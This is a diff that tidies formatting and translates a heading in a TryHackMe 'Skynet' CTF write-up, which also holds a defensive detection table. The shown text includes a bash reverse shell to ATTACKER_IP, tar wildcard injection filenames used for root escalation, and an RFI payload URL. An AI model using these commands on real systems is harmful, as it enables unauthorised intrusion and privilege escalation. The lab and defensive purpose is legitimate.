@@ -363,7 +363,7 @@ Let me find all the SUID/SGID executables:
 ```bash
 find / -type f -a \( -perm -u+s -o -perm -g+s \) -exec ls -l {} \; 2> /dev/null
 
-<type f -a \( -perm -u+s -o -perm -g+s \) -exec ls -l {} \; 2> /dev/null     
+find / -type f -a \( -perm -u+s -o -perm -g+s \) -exec ls -l {} \; 2> /dev/null     
 -rwsr-xr-x 1 root root 35600 Mar  6  2017 /sbin/mount.cifs
 -rwxr-sr-x 1 root shadow 35600 Apr  9  2018 /sbin/unix_chkpwd
 [...]
@@ -408,17 +408,17 @@ Before moving forward, I have to explain an interesting *tar* behavior. Let's sa
 ```bash
 tar cf /home/milesdyson/backups/backup.tgz <SOME_FILES> --checkpoint=1 --checkpoint-action=exec=<COMMAND> <SOME_OTHER_FILES>
 ```
-A <COMMAND> as *root* user will be launched. I can't edit the *tar* flag directly but I can trick it into *believing* a file is a flag. How? Given that *backup.sh* contains a wildcard in its *tar* command:
+A `<COMMAND>` as *root* user will be launched. I can't edit the *tar* flag directly but I can trick it into *believing* a file is a flag. How? Given that *backup.sh* contains a wildcard in its *tar* command:
 ```bash
 tar cf /home/milesdyson/backups/backup.tgz *
 ```
-every file in */var/www/html* will be archived, generating the command I saw in *pspy64*'s output. I can then produce two files, one named: *--checkpoint=1* and another one named *--checkpoint-action=<PAYLOAD_EXPLOIT>*.
+every file in */var/www/html* will be archived, generating the command I saw in *pspy64*'s output. I can then produce two files, one named: `--checkpoint=1` and another one named `--checkpoint-action=<PAYLOAD_EXPLOIT>`.
 Let me start by creating a bash reverse shell:
 ```bash
 www-data@skynet:/var/www/html$ echo '#!/bin/bash' > shell.sh
 echo '#!/bin/bash' > shell.sh
 www-data@skynet:/var/www/html$ echo 'sh -i >& /dev/tcp/ATTACKER_IP/4445 0>&1' >> shell.sh
-<ml$ echo 'sh -i >& /dev/tcp/ATTACKER_IP/4445 0>&1' >> shell.sh
+echo 'sh -i >& /dev/tcp/ATTACKER_IP/4445 0>&1' >> shell.sh
 ```
 Then I have to create the aforementioned files/flags but before that I would like to explain something.
 As I hinted earlier, there are some boundaries on how *shell.sh* must be launched: I can't simply write *--checkpoint-action=exec=shell.sh* because the shell looks for **shell.sh in PATH**, but obviously this file is not part of that. So, maybe *--checkpoint-action=exec=./shell.sh*? Again no: **/** character is the only one that is not allowed in filenames. Solution: invoke an interpreter (*bash*) and pass a file (*shell.sh*) as an argument.
@@ -427,7 +427,7 @@ With that cleared up, I create two empty files: one is named *--checkpoint=1* an
 www-data@skynet:/var/www/html$ touch -- '--checkpoint=1'
 touch -- '--checkpoint=1'
 www-data@skynet:/var/www/html$ touch -- '--checkpoint-action=exec=bash shell.sh'
-<ml$ touch -- '--checkpoint-action=exec=bash shell.sh'   
+touch -- '--checkpoint-action=exec=bash shell.sh'   
 ```
 Hopefully this will produce something like:
 ```bash
@@ -470,7 +470,7 @@ cat root.txt
 | Anonymous SMB share and download | Guest/anonymous session from an external IP in the Samba log (*/var/log/samba*); if *vfs objects = full_audit*, file reads are logged | Anonymous login to a share from an external IP | Don't expose anonymous shares; SMB shouldn't be reachable from the Internet; alert on anonymous auth; turn full_audit on |
 | Hydra brute force and SquirrelMail login | SquirrelMail authenticates via IMAP (Dovecot), as a result only one successful login after a burst of failed login attempts in the auth/dovecot log. Moreover, an abundance of POST requests to redirect.php | Many failures for *milesdyson* in a few seconds, followed by one success from the same failing IP address | *fail2ban*: it bans the IP after N attempts. In addition to that: rate limiting on the endpoint, account lockout, MFA on webmail |
 | Authenticated access to *milesdyson* share | *milesdyson* authenticates from an unusual IP and reads *important.txt* in the Samba log | milesdyson authenticating to his own private share from an unusual IP — the same IP that brute-forced the webmail minutes earlier | Alert on access to a sensitive share from new IPs; again, SMB should not be externally reachable |
-| RFI/LFI in Cuppa CMS followed by a reverse shell | *access.log* contains urlConfig=../../../etc/passwd, indicating an LFI, and urlConfig=http://ATTACKER_IP:8000/shell.php, denoting an RFI (huge red flag due to a URL inside a parameter), followed by an outbound connection to :8000 and the reverse shell takes *www-data* toward :4444 | A request with *../* or *http://* embedded in its parameter indicates a File Inclusion, a web server opens an outbound connection to a random IP and the *apache/www-data* process spawns a shell | Patch or remove vulnerable Cuppa. WAF rule for inclusion patterns (../, http://, php://). In PHP, turn *allow_url_include / allow_url_fopen* off. Egress filtering |
+| RFI/LFI in Cuppa CMS followed by a reverse shell | *access.log* contains urlConfig=../../../etc/passwd, indicating an LFI, and urlConfig=http://ATTACKER_IP:8000/shell.php, denoting an RFI (huge red flag due to a URL inside a parameter), followed by an outbound connection to :8000 and the reverse shell takes *www-data* towards :4444 | A request with *../* or *http://* embedded in its parameter indicates a File Inclusion, a web server opens an outbound connection to a random IP and the *apache/www-data* process spawns a shell | Patch or remove vulnerable Cuppa. WAF rule for inclusion patterns (../, http://, php://). In PHP, turn *allow_url_include / allow_url_fopen* off. Egress filtering |
 | *pspy64* upload inside */tmp* | Outbound *wget* from *www-data* to :8000; a new binary dropped in */tmp* and run | *www-data* downloads a binary from an external IP and launches it | Mount */tmp* with *noexec*. Again, egress filtering. FIM/alert on new executables in */tmp* |
 | *tar* wildcard injection to escalate privileges | The files *--checkpoint=1*, *--checkpoint-action=exec=bash shell.sh* and *shell.sh* appear in */var/www/html/*. auditd *execve* catches root running *tar ... --checkpoint-action=...*, followed by a root-owned process connecting out to :4445 | Files with flag-like names (starting with *--*) in a web root; the backup cron's *tar*, which normally only archives, suddenly spawning a shell; a root process opening an outbound connection | FIM on */var/www/html*; don't use a wildcard with *tar* in a root cron job; least privilege — a backup shouldn't run as root over a folder writable by *www-data* |
 
@@ -478,7 +478,7 @@ cat root.txt
 
 ---
 
-## 5. Riferimenti
+## 5. References
 
 - Room: https://tryhackme.com/room/skynet
 - CVE-2022-25486: https://nvd.nist.gov/vuln/detail/CVE-2022-25486
